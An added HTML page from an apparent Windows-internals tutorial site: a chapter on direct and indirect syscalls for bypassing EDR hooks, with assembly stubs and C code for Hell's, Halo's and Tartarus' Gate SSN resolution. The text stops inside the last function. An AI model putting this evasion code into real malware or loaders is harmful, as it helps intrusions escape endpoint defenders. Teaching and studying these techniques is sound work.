@@ -1,0 +1,638 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Direct & Indirect Syscalls · Malek Abbes</title>
+<meta name="description" content="SysWhispers, Hell&#x27;s / Halo&#x27;s / Tartarus&#x27; Gate, indirect syscalls, SSN resolution.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html" class="active"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="13-module-stomping.html">&#8592; Module Stomping &amp; DLL Hollowing</a><a href="15-unhooking.html">Unhooking Techniques &#8594;</a></nav>
+  <span class="kicker">Part III · OFFENSIVE TRADECRAFT · Chapter 14 &middot; 12 min read</span>
+  <h1>Direct &amp; Indirect Syscalls</h1>
+  <article class="prose">
+<h2 id="the-core-idea">The Core Idea</h2>
+<p>EDR hooks ntdll.dll functions - the last user-mode layer before the kernel. Direct and indirect syscalls bypass these hooks by executing the <code>syscall</code> instruction without going through the hooked code in ntdll.</p>
+<div class="highlight"><pre><span></span><code>Normal (hooked) path:
+  Your code → ntdll!NtAllocateVirtualMemory → JMP to EDR → EDR logs → trampoline → syscall → kernel
+
+Direct syscall:
+  Your code → syscall instruction (in your binary) → kernel
+  ntdll is never called. EDR hook never runs.
+
+Indirect syscall:
+  Your code → set up args + syscall number → JMP to ntdll's syscall;ret gadget → kernel
+  ntdll hook code is skipped but the final syscall instruction executes FROM ntdll.
+</code></pre></div>
+
+<h2 id="system-service-numbers-ssns">System Service Numbers (SSNs)</h2>
+<p>Every NT function has a corresponding <strong>System Service Number</strong> (SSN) - an index into the kernel's System Service Descriptor Table (SSDT). The SSN tells the kernel which function to call.</p>
+<div class="highlight"><pre><span></span><code><span class="c1">; ntdll!NtAllocateVirtualMemory on Windows 10 21H2:</span>
+<span class="nf">mov</span><span class="w"> </span><span class="no">r10</span><span class="p">,</span><span class="w"> </span><span class="no">rcx</span><span class="w">           </span><span class="c1">; move 1st arg (calling convention)</span>
+<span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x18</span><span class="w">          </span><span class="c1">; SSN = 0x18</span>
+<span class="nf">syscall</span><span class="w">                </span><span class="c1">; enter kernel, dispatch to SSDT[0x18]</span>
+<span class="nf">ret</span>
+</code></pre></div>
+
+<p><strong>The problem:</strong> SSNs change between Windows versions. <code>NtAllocateVirtualMemory</code> might be <code>0x18</code> on one build and <code>0x19</code> on another. Hardcoding SSNs means your tool only works on one Windows version.</p>
+<h3 id="ssn-table-example-varies-by-build">SSN Table (Example - Varies By Build)</h3>
+<table>
+<thead>
+<tr>
+<th>Function</th>
+<th>Win10 1809</th>
+<th>Win10 21H2</th>
+<th>Win11 22H2</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>NtAllocateVirtualMemory</td>
+<td>0x18</td>
+<td>0x18</td>
+<td>0x18</td>
+</tr>
+<tr>
+<td>NtProtectVirtualMemory</td>
+<td>0x50</td>
+<td>0x50</td>
+<td>0x50</td>
+</tr>
+<tr>
+<td>NtWriteVirtualMemory</td>
+<td>0x3A</td>
+<td>0x3A</td>
+<td>0x3A</td>
+</tr>
+<tr>
+<td>NtCreateThreadEx</td>
+<td>0xC2</td>
+<td>0xC7</td>
+<td>0xCF</td>
+</tr>
+<tr>
+<td>NtOpenProcess</td>
+<td>0x26</td>
+<td>0x26</td>
+<td>0x26</td>
+</tr>
+<tr>
+<td>NtCreateSection</td>
+<td>0x4A</td>
+<td>0x4A</td>
+<td>0x4A</td>
+</tr>
+<tr>
+<td>NtMapViewOfSection</td>
+<td>0x28</td>
+<td>0x28</td>
+<td>0x28</td>
+</tr>
+</tbody>
+</table>
+<p>Some SSNs are stable across versions (like <code>NtAllocateVirtualMemory</code> at 0x18), others shift.</p>
+<h2 id="direct-syscalls">Direct Syscalls</h2>
+<h3 id="the-simplest-approach-hardcoded-ssn">The Simplest Approach: Hardcoded SSN</h3>
+<div class="highlight"><pre><span></span><code><span class="c1">; x64 Windows - NtAllocateVirtualMemory via direct syscall</span>
+<span class="nf">section</span><span class="w"> </span><span class="no">.text</span>
+<span class="nf">global</span><span class="w"> </span><span class="no">NtAllocateVirtualMemory_Direct</span>
+
+<span class="nl">NtAllocateVirtualMemory_Direct:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">r10</span><span class="p">,</span><span class="w"> </span><span class="no">rcx</span><span class="w">          </span><span class="c1">; calling convention: arg1 goes to r10</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x18</span><span class="w">         </span><span class="c1">; SSN for NtAllocateVirtualMemory</span>
+<span class="w">    </span><span class="nf">syscall</span><span class="w">               </span><span class="c1">; transition to kernel</span>
+<span class="w">    </span><span class="nf">ret</span><span class="w">                   </span><span class="c1">; return to caller</span>
+</code></pre></div>
+
+<p>Call it from C:</p>
+<div class="highlight"><pre><span></span><code><span class="k">extern</span><span class="w"> </span><span class="n">NTSTATUS</span><span class="w"> </span><span class="nf">NtAllocateVirtualMemory_Direct</span><span class="p">(</span>
+<span class="w">    </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">ProcessHandle</span><span class="p">,</span>
+<span class="w">    </span><span class="n">PVOID</span><span class="w"> </span><span class="o">*</span><span class="n">BaseAddress</span><span class="p">,</span>
+<span class="w">    </span><span class="n">ULONG_PTR</span><span class="w"> </span><span class="n">ZeroBits</span><span class="p">,</span>
+<span class="w">    </span><span class="n">PSIZE_T</span><span class="w"> </span><span class="n">RegionSize</span><span class="p">,</span>
+<span class="w">    </span><span class="n">ULONG</span><span class="w"> </span><span class="n">AllocationType</span><span class="p">,</span>
+<span class="w">    </span><span class="n">ULONG</span><span class="w"> </span><span class="n">Protect</span>
+<span class="p">);</span>
+
+<span class="c1">// Usage - looks like a normal API call but goes straight to kernel</span>
+<span class="n">PVOID</span><span class="w"> </span><span class="n">base</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="n">SIZE_T</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">4096</span><span class="p">;</span>
+<span class="n">NtAllocateVirtualMemory_Direct</span><span class="p">(</span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">base</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">size</span><span class="p">,</span>
+<span class="w">                                </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+</code></pre></div>
+
+<p><strong>Problem:</strong> Hardcoded SSN - breaks on other Windows versions.</p>
+<h2 id="syswhispers-automated-syscall-stub-generation">SysWhispers - Automated Syscall Stub Generation</h2>
+<h3 id="syswhispers1">SysWhispers1</h3>
+<p>Generates assembly stubs with hardcoded SSNs for each Windows version. At runtime, detects the OS version and uses the right SSN:</p>
+<div class="highlight"><pre><span></span><code><span class="nl">NtAllocateVirtualMemory:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">r10</span><span class="p">,</span><span class="w"> </span><span class="no">rcx</span>
+<span class="w">    </span><span class="nf">cmp</span><span class="w"> </span><span class="no">dword</span><span class="w"> </span><span class="no">ptr</span><span class="w"> </span><span class="p">[</span><span class="no">version</span><span class="p">],</span><span class="w"> </span><span class="no">WIN10_21H2</span>
+<span class="w">    </span><span class="nf">je</span><span class="w">  </span><span class="no">_win10_21h2</span>
+<span class="w">    </span><span class="nf">cmp</span><span class="w"> </span><span class="no">dword</span><span class="w"> </span><span class="no">ptr</span><span class="w"> </span><span class="p">[</span><span class="no">version</span><span class="p">],</span><span class="w"> </span><span class="no">WIN11_22H2</span>
+<span class="w">    </span><span class="nf">je</span><span class="w">  </span><span class="no">_win11_22h2</span>
+<span class="w">    </span><span class="c1">; ...</span>
+<span class="nl">_win10_21h2:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x18</span>
+<span class="w">    </span><span class="nf">syscall</span>
+<span class="w">    </span><span class="nf">ret</span>
+<span class="nl">_win11_22h2:</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">eax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x18</span>
+<span class="w">    </span><span class="nf">syscall</span>
+<span class="w">    </span><span class="nf">ret</span>
+</code></pre></div>
+
+<p><strong>Problem:</strong> Generates large stubs with many version checks. The pattern of <code>mov r10, rcx; mov eax, imm32; syscall</code> in your binary is now a signature itself.</p>
+<h3 id="syswhispers2">SysWhispers2</h3>
+<p>Instead of version branching, resolves SSNs at runtime by sorting ntdll's Zw functions:</p>
+<div class="highlight"><pre><span></span><code>Insight: SSNs are assigned in alphabetical order of Zw function names.
+
+ntdll exports:
+  ZwAcceptConnectPort          → SSN 0
+  ZwAccessCheck                → SSN 1
+  ZwAccessCheckAndAuditAlarm   → SSN 2
+  ...
+  ZwAllocateVirtualMemory      → SSN 0x18
+  ...
+
+Algorithm:
+  1. Walk ntdll's export table
+  2. Collect all Zw* function addresses
+  3. Sort them by address (they're sequential in memory)
+  4. The index in the sorted list IS the SSN
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1">// Pseudocode for SSN resolution</span>
+<span class="n">DWORD</span><span class="w"> </span><span class="nf">get_ssn</span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">func_name</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// Get all Zw* exports from ntdll</span>
+<span class="w">    </span><span class="c1">// Sort by function address</span>
+<span class="w">    </span><span class="c1">// Find target function in sorted list</span>
+<span class="w">    </span><span class="c1">// Its index = SSN</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">ssn</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">each</span><span class="w"> </span><span class="n">export</span><span class="w"> </span><span class="n">in</span><span class="w"> </span><span class="n">sorted_list</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strcmp</span><span class="p">(</span><span class="n">export</span><span class="p">.</span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">func_name</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="n">ssn</span><span class="p">;</span>
+<span class="w">        </span><span class="n">ssn</span><span class="o">++</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Problem:</strong> Still executes <code>syscall</code> from your own code. EDR call stack analysis sees the return address in your binary, not in ntdll.dll.</p>
+<h3 id="syswhispers3">SysWhispers3</h3>
+<p>Adds <strong>indirect syscall</strong> support - the <code>syscall</code> instruction executes from inside ntdll.dll, not your binary. Covered below.</p>
+<h2 id="hells-gate">Hell's Gate</h2>
+<p>Resolves SSNs by reading them directly from the (potentially hooked) ntdll function at runtime.</p>
+<p><strong>The insight:</strong> Even when a function is hooked, the EDR only overwrites the first few bytes (the JMP). The SSN is in <code>mov eax, &lt;SSN&gt;</code> which is bytes 4-8 of the function. If the hook is a 5-byte JMP, it overwrites the first instruction but the SSN assignment (starting at byte 3) might still be intact.</p>
+<p><strong>Wait - a 5-byte JMP overwrites bytes 0-4, and <code>mov eax, SSN</code> starts at byte 3.</strong> So on most hooks, the SSN bytes ARE overwritten. Hell's Gate handles this:</p>
+<div class="highlight"><pre><span></span><code><span class="n">DWORD</span><span class="w"> </span><span class="nf">HellsGate</span><span class="p">(</span><span class="n">PVOID</span><span class="w"> </span><span class="n">func_addr</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">func</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">func_addr</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// Case 1: Function is NOT hooked (clean)</span>
+<span class="w">    </span><span class="c1">// Bytes: 4C 8B D1   B8 XX XX 00 00</span>
+<span class="w">    </span><span class="c1">//        mov r10,rcx mov eax, SSN</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">func</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x4C</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x8B</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xD1</span><span class="w"> </span><span class="o">&amp;&amp;</span>
+<span class="w">        </span><span class="n">func</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xB8</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">6</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x00</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">7</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x00</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="c1">// SSN is at bytes 4-5</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)(</span><span class="n">func</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">4</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// Case 2: Function IS hooked - can't read SSN directly</span>
+<span class="w">    </span><span class="c1">// Fall back to reading a neighboring function</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">FAILED</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>When the function is hooked, Hell's Gate fails.</strong> That's where Halo's Gate comes in.</p>
+<h2 id="halos-gate">Halo's Gate</h2>
+<p>Extension of Hell's Gate. When the target function is hooked, look at <strong>neighboring functions</strong> (the one above or below in ntdll's export table). SSNs are sequential, so:</p>
+<div class="highlight"><pre><span></span><code>If NtAllocateVirtualMemory (SSN 0x18) is hooked, but
+   NtOpenProcess (SSN 0x26) is NOT hooked:
+
+   Distance = 0x26 - 0x18 = 14 functions apart
+   Read NtOpenProcess's SSN from its clean bytes = 0x26
+   Target SSN = 0x26 - 14 = 0x18  ✓
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="n">DWORD</span><span class="w"> </span><span class="nf">HalosGate</span><span class="p">(</span><span class="n">PVOID</span><span class="w"> </span><span class="n">func_addr</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">func</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">func_addr</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// Try direct read first (Hell's Gate)</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">func</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x4C</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x8B</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xD1</span><span class="w"> </span><span class="o">&amp;&amp;</span>
+<span class="w">        </span><span class="n">func</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xB8</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)(</span><span class="n">func</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">4</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// Function is hooked - search neighbors</span>
+<span class="w">    </span><span class="c1">// Syscall stubs in ntdll are evenly spaced (32 bytes apart on most versions)</span>
+
+<span class="w">    </span><span class="c1">// Search downward (next functions)</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">1</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">500</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">neighbor</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">func</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="p">(</span><span class="n">i</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="mi">32</span><span class="p">);</span><span class="w">  </span><span class="c1">// 32 bytes per stub (typical)</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">neighbor</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x4C</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">neighbor</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x8B</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">neighbor</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xD1</span><span class="w"> </span><span class="o">&amp;&amp;</span>
+<span class="w">            </span><span class="n">neighbor</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xB8</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="c1">// Found an unhooked neighbor</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">neighbor_ssn</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)(</span><span class="n">neighbor</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">4</span><span class="p">);</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="n">neighbor_ssn</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="n">i</span><span class="p">;</span><span class="w">  </span><span class="c1">// Our SSN = neighbor's SSN - distance</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// Search upward (previous functions)</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">1</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">500</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">neighbor</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">func</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="p">(</span><span class="n">i</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="mi">32</span><span class="p">);</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">neighbor</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x4C</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">neighbor</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x8B</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">neighbor</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xD1</span><span class="w"> </span><span class="o">&amp;&amp;</span>
+<span class="w">            </span><span class="n">neighbor</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xB8</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">neighbor_ssn</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)(</span><span class="n">neighbor</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">4</span><span class="p">);</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="n">neighbor_ssn</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">i</span><span class="p">;</span><span class="w">  </span><span class="c1">// Our SSN = neighbor's SSN + distance</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">FAILED</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h2 id="tartarus-gate">Tartarus' Gate</h2>
+<p>Handles EDRs that hook <strong>many consecutive functions</strong> (multiple neighbors also hooked). Tartarus' Gate looks for the <code>mov eax</code> pattern differently, accounting for additional bytes the EDR might insert:</p>
+<div class="highlight"><pre><span></span><code><span class="n">DWORD</span><span class="w"> </span><span class="nf">TartarusGate</span><span class="p">(</span><span class="n">PVOID</span><span class="w"> </span><span class="n">func_addr</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">func</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">func_addr</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// Standard check (clean function)</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">func</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0x4C</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">func</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mh">0xB8</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="o">*</span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)(</span><span class="n">func</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">4</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// Hooked - search further and handle different hook sizes</span>
+<span class="w">    </span><span class="c1">// Some EDRs use larger hooks (10-14 bytes), shifting the SSN pattern</span>
+
+<span class="w">    </span><span class="c1">// Search neighbors, but check deeper into each function</span>
+<span class="w">    </span><span class="c1">// because the hook might not be at the standard offset</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">1</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">500</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="c1">// Check both up and down</span>
